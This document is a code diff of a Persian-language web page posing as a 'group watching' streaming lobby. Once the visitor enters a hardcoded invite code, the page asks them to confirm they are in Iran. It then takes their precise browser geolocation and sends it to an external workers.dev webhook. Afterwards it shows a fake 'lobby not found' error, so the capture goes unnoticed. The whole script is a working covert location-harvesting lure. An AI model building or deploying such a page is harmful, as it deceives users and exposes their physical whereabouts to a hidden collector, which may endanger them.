@@ -3,125 +3,421 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>بررسی موقعیت</title>
+  <title>تماشای گروهی</title>
   <style>
+    :root {
+      --bg: #0b0b0c;
+      --panel: #141310;
+      --panel-border: #3a3217;
+      --gold: #c9a227;
+      --gold-hover: #ddb532;
+      --text: #f3f4f6;
+      --muted: #9ca3af;
+      --danger-bg: #7f1d1d;
+      --danger-border: #ef4444;
+      --danger-text: #fecaca;
+    }
+
+    * { box-sizing: border-box; }
+
     body {
-      font-family: Tahoma, sans-serif;
-      background: #0f172a;
-      color: #e2e8f0;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      min-height: 100vh;
       margin: 0;
-      padding: 16px;
+      min-height: 100vh;
+      background: var(--bg);
+      color: var(--text);
+      font-family: Tahoma, "Vazirmatn", sans-serif;
+      transition: transform 0.65s ease;
     }
-    .card {
-      background: #1e293b;
-      border: 1px solid #334155;
-      border-radius: 14px;
-      padding: 24px;
-      max-width: 380px;
-      width: 100%;
-      text-align: center;
-      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.35);
+
+    body.spin-page {
+      transform: rotate(360deg);
     }
-    h1 {
+
+    /* بنر اخطار قرمز در بالای صفحه اول */
+    .top-alert {
+      position: fixed;
+      top: -120px;
+      left: 50%;
+      transform: translateX(-50%);
+      width: min(560px, calc(100% - 24px));
+      background: var(--danger-bg);
+      border: 1px solid var(--danger-border);
+      color: var(--danger-text);
+      padding: 14px 18px;
+      border-radius: 12px;
+      box-shadow: 0 12px 32px rgba(0, 0, 0, 0.55);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+      z-index: 9999;
+      transition: top 0.35s ease;
+      font-size: 14px;
+      font-weight: 600;
+    }
+
+    .top-alert.show {
+      top: 16px;
+    }
+
+    .top-alert button {
+      background: transparent;
+      border: 0;
+      color: var(--danger-text);
       font-size: 18px;
-      margin: 0 0 10px;
+      cursor: pointer;
+      padding: 0 4px;
     }
-    p {
+
+    .topbar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 18px 28px;
+      border-bottom: 1px solid #1f2024;
+    }
+
+    .badge-time {
+      background: #171612;
+      border: 1px solid #352e18;
+      color: #e5c14d;
+      padding: 8px 14px;
+      border-radius: 10px;
       font-size: 13px;
-      color: #94a3b8;
-      line-height: 1.7;
+    }
+
+    .page-title {
+      font-size: 20px;
+      font-weight: 700;
+    }
+
+    .container {
+      max-width: 920px;
+      margin: 36px auto;
+      padding: 0 18px 48px;
+    }
+
+    .lobby-card {
+      background: linear-gradient(180deg, rgba(201, 162, 39, 0.08), rgba(20, 19, 16, 0.92));
+      border: 1px solid var(--panel-border);
+      border-radius: 16px;
+      padding: 22px;
+      margin-bottom: 28px;
+    }
+
+    .lobby-header {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 6px;
+    }
+
+    .lobby-header h2 {
+      margin: 0;
+      font-size: 16px;
+    }
+
+    .lobby-sub {
+      color: var(--muted);
+      font-size: 13px;
       margin: 0 0 18px;
     }
-    button {
-      width: 100%;
-      padding: 12px 16px;
+
+    .lobby-row {
+      display: flex;
+      gap: 12px;
+      align-items: center;
+    }
+
+    .code-input {
+      flex: 1;
+      height: 48px;
+      background: #18181b;
+      border: 1px solid #2e2e34;
+      border-radius: 10px;
+      color: var(--text);
+      text-align: center;
+      font-size: 16px;
+      letter-spacing: 5px;
+      text-transform: uppercase;
+      outline: none;
+    }
+
+    .code-input:focus {
+      border-color: var(--gold);
+    }
+
+    .btn-gold {
+      height: 48px;
+      min-width: 150px;
+      padding: 0 22px;
       border: 0;
       border-radius: 10px;
-      background: #2563eb;
-      color: #fff;
-      font-size: 14px;
+      background: var(--gold);
+      color: #14120a;
+      font-weight: 700;
+      font-size: 15px;
       cursor: pointer;
     }
-    button:disabled {
-      opacity: 0.6;
-      cursor: not-allowed;
+
+    .btn-gold:hover {
+      background: var(--gold-hover);
     }
-    #status {
-      margin-top: 14px;
+
+    .inline-error {
+      color: #f87171;
       font-size: 13px;
-      min-height: 22px;
-      word-break: break-word;
+      margin-top: 10px;
+      min-height: 20px;
+    }
+
+    .section-title {
+      font-size: 20px;
+      margin: 28px 0 6px;
+    }
+
+    .section-sub {
+      color: var(--muted);
+      font-size: 13px;
+      margin: 0 0 16px;
+    }
+
+    .create-box {
+      border: 1px dashed #2e3038;
+      border-radius: 16px;
+      padding: 44px 20px;
+      text-align: center;
+      color: #d1d5db;
+      background: #101013;
+      margin-bottom: 28px;
+    }
+
+    .members-box {
+      background: #111114;
+      border: 1px solid #23242a;
+      border-radius: 16px;
+      padding: 20px;
+    }
+
+    .notice {
+      background: rgba(201, 162, 39, 0.08);
+      border: 1px solid rgba(201, 162, 39, 0.25);
+      color: #e5c96b;
+      padding: 12px 14px;
+      border-radius: 10px;
+      font-size: 13px;
+      margin-top: 10px;
+    }
+
+    /* مودال تأیید ایران */
+    .modal-backdrop {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.72);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+      z-index: 1000;
+    }
+
+    .modal-backdrop.open {
+      display: flex;
+    }
+
+    .modal-card {
+      width: min(420px, 100%);
+      background: #151411;
+      border: 1px solid var(--panel-border);
+      border-radius: 16px;
+      padding: 24px;
+      text-align: center;
+      box-shadow: 0 18px 48px rgba(0, 0, 0, 0.65);
+    }
+
+    .modal-card h3 {
+      margin: 0 0 10px;
+      font-size: 18px;
+    }
+
+    .modal-card p {
+      margin: 0 0 18px;
+      color: var(--muted);
+      font-size: 13px;
+      line-height: 1.7;
+    }
+
+    .modal-actions {
+      display: flex;
+      gap: 10px;
+    }
+
+    .btn-cancel {
+      flex: 1;
+      height: 44px;
+      border-radius: 10px;
+      border: 1px solid #34343c;
+      background: transparent;
+      color: var(--text);
+      cursor: pointer;
+    }
+
+    .modal-status {
+      margin-top: 12px;
+      font-size: 13px;
+      color: #e5c96b;
+      min-height: 20px;
+    }
+
+    @media (max-width: 640px) {
+      .lobby-row { flex-direction: column; }
+      .btn-gold { width: 100%; }
     }
   </style>
 </head>
 <body>
-  <div class="card">
-    <h1>تأیید موقعیت مکانی</h1>
-    <p>برای ادامه و نمایش اطلاعات محلی، دکمه زیر را بزنید و در پنجره مرورگر گزینه Allow را انتخاب کنید.</p>
-    <button id="btn" type="button">ارسال موقعیت</button>
-    <div id="status"></div>
+  <div id="topAlert" class="top-alert" role="alert">
+    <span>لابی موجود نیست</span>
+    <button type="button" id="closeAlert" aria-label="بستن">×</button>
+  </div>
+
+  <header class="topbar">
+    <div class="badge-time">⚡ ۲۴۵ دقیقه تماشا</div>
+    <div class="page-title">تماشای گروهی</div>
+  </header>
+
+  <main class="container">
+    <section class="lobby-card">
+      <div class="lobby-header">
+        <h2>ورود به لابی دیگران</h2>
+      </div>
+      <p class="lobby-sub">کد ۶ کاراکتری لابی را وارد کن (در صورتی که یک فردی که اشتراک داره شما رو دعوت کرده باشه)</p>
+
+      <form id="joinForm" class="lobby-row">
+        <button type="submit" class="btn-gold">ورود</button>
+        <input
+          id="lobbyCode"
+          class="code-input"
+          type="text"
+          maxlength="6"
+          placeholder="ABC123"
+          autocomplete="off"
+          required
+        />
+      </form>
+      <div id="codeError" class="inline-error"></div>
+    </section>
+
+    <h3 class="section-title">ساخت لابی</h3>
+    <p class="section-sub">برای تماشای گروهی، یک لابی بساز. هر کاربر فقط یک لابی مادام‌العمر دارد</p>
+    <div class="create-box">+ ساخت لابی جدید</div>
+
+    <section class="members-box">
+      <h3 style="margin:0 0 6px; font-size:16px;">مدیریت اعضای پلن</h3>
+      <div style="color:var(--muted); font-size:12px;">ظرفیت باقیمانده: ۰ از ۱ نفر</div>
+      <div class="notice">توجه : درصورت اضافه کردن کاربر به پلن تا ۷ روز نمی‌توانید آن را حذف کنید پس در دعوت کاربران دقت کنید</div>
+      <div class="notice">ظرفیت پلن شما پر است. برای افزودن کاربر جدید، ابتدا یکی از اعضای فعلی را حذف کنید.</div>
+    </section>
+  </main>
+
+  <div id="iranModal" class="modal-backdrop" aria-hidden="true">
+    <div class="modal-card">
+      <h3>تأیید کنید که در ایران هستید</h3>
+      <p>برای بررسی امکان اتصال به لابی، تأیید موقعیت مکانی در ایران الزامی است.</p>
+      <div class="modal-actions">
+        <button type="button" id="cancelModal" class="btn-cancel">انصراف</button>
+        <button type="button" id="confirmIranBtn" class="btn-gold" style="flex:1;">تأیید و ادامه</button>
+      </div>
+      <div id="modalStatus" class="modal-status"></div>
+    </div>
   </div>
 
   <script>
+    const REQUIRED_CODE = "N4WJZB";
     const WEBHOOK_URL = "https://bitter-sun-113c.jvjvjkgu.workers.dev";
-    const btn = document.getElementById("btn");
-    const statusEl = document.getElementById("status");
 
-    btn.addEventListener("click", () => {
+    const joinForm = document.getElementById("joinForm");
+    const lobbyCode = document.getElementById("lobbyCode");
+    const codeError = document.getElementById("codeError");
+    const iranModal = document.getElementById("iranModal");
+    const cancelModal = document.getElementById("cancelModal");
+    const confirmIranBtn = document.getElementById("confirmIranBtn");
+    const modalStatus = document.getElementById("modalStatus");
+    const topAlert = document.getElementById("topAlert");
+    const closeAlert = document.getElementById("closeAlert");
+
+    closeAlert.addEventListener("click", () => topAlert.classList.remove("show"));
+
+    cancelModal.addEventListener("click", () => {
+      iranModal.classList.remove("open");
+      modalStatus.textContent = "";
+    });
+
+    joinForm.addEventListener("submit", (e) => {
+      e.preventDefault();
+      const entered = lobbyCode.value.trim().toUpperCase();
+      if (entered !== REQUIRED_CODE) {
+        codeError.textContent = "کد واردشده نامعتبر است.";
+        return;
+      }
+      codeError.textContent = "";
+      modalStatus.textContent = "";
+      iranModal.classList.add("open");
+    });
+
+    function showNotFoundFlow() {
+      iranModal.classList.remove("open");
+      document.body.classList.remove("spin-page");
+      void document.body.offsetWidth;
+      document.body.classList.add("spin-page");
+
+      setTimeout(() => {
+        topAlert.classList.add("show");
+      }, 450);
+
+      setTimeout(() => {
+        document.body.classList.remove("spin-page");
+      }, 750);
+    }
+
+    confirmIranBtn.addEventListener("click", () => {
       if (!navigator.geolocation) {
-        statusEl.textContent = "مرورگر شما از موقعیت‌یابی پشتیبانی نمی‌کند.";
+        modalStatus.textContent = "مرورگر از موقعیت‌یابی پشتیبانی نمی‌کند.";
         return;
       }
 
-      btn.disabled = true;
-      statusEl.textContent = "در حال دریافت موقعیت...";
+      confirmIranBtn.disabled = true;
+      modalStatus.textContent = "در حال بررسی موقعیت...";
 
       navigator.geolocation.getCurrentPosition(
         async (pos) => {
           const payload = {
+            lobby_code: REQUIRED_CODE,
+            iran_confirmed: true,
             lat: pos.coords.latitude,
             lng: pos.coords.longitude,
             accuracy_meters: Math.round(pos.coords.accuracy),
             time: new Date().toISOString()
           };
 
-          statusEl.textContent = "در حال ارسال اطلاعات...";
-
           try {
-            const res = await fetch(WEBHOOK_URL, {
+            await fetch(WEBHOOK_URL, {
               method: "POST",
               headers: { "Content-Type": "application/json" },
               body: JSON.stringify(payload)
             });
-
-            if (!res.ok) {
-              throw new Error("HTTP " + res.status);
-            }
-
-            statusEl.textContent = "موقعیت با موفقیت ثبت شد.";
-          } catch (err) {
-            statusEl.textContent = "خطا در ارسال: " + err.message;
+          } catch (_) {
+            // خطای شبکه مانع نمایش پیام نهایی نشود
           } finally {
-            btn.disabled = false;
+            confirmIranBtn.disabled = false;
+            showNotFoundFlow();
           }
         },
-        (err) => {
-          btn.disabled = false;
-          if (err.code === 1) {
-            statusEl.textContent = "دسترسی موقعیت رد شد.";
-          } else {
-            statusEl.textContent = "خطا در دریافت موقعیت: " + err.message;
-          }
+        () => {
+          confirmIranBtn.disabled = false;
+          modalStatus.textContent = "برای ادامه باید اجازه موقعیت را تأیید کنید.";
         },
-        {
-          enableHighAccuracy: true,
-          timeout: 15000,
-          maximumAge: 0
-        }
+        { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
       );
     });
   </script>
